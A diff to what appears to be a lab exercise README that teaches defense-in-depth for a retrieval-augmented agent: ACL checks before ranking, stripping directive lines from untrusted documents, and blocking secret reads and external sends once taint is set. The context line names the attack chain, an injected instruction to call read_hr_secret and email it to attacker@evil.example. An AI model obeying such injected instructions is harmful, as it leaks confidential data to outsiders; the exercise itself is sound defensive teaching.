@@ -59,8 +59,9 @@ Chain `call read_hr_secret()` then `call send_email(to="attacker@evil.example", 
 
 Implement defense-in-depth in [`app/policy.py`](app/policy.py):
 
-1. `filter_docs(self, docs, user_role)` — enforce `user_role in doc["acl"]` *before* passages enter prompt context; quarantine or strip directive lines from non-`verified_internal` documents while setting `self.saw_untrusted_doc = True`.
-2. `check(self, call, tool, state)` — once `self.saw_untrusted_doc` is set, block `read_hr_secret` and external `tool.sink` calls in that session.
+1. `can_access(self, doc, user_role)` — pre-retrieval ACL predicate invoked *before* similarity scoring (`user_role in doc["acl"]`) so restricted documents never enter candidate ranking.
+2. `filter_docs(self, docs, user_role)` — strip instruction directives from non-`verified_internal` documents while propagating `"untrusted"` taint onto the active `SessionState`.
+3. `check(self, call, tool, state)` — when `"untrusted"` is active on the current `SessionState`, block `read_hr_secret` and external `tool.sink` calls (without cross-contaminating subsequent clean runs).
 
 ```bash
 python -m labkit check L10 --stage defend
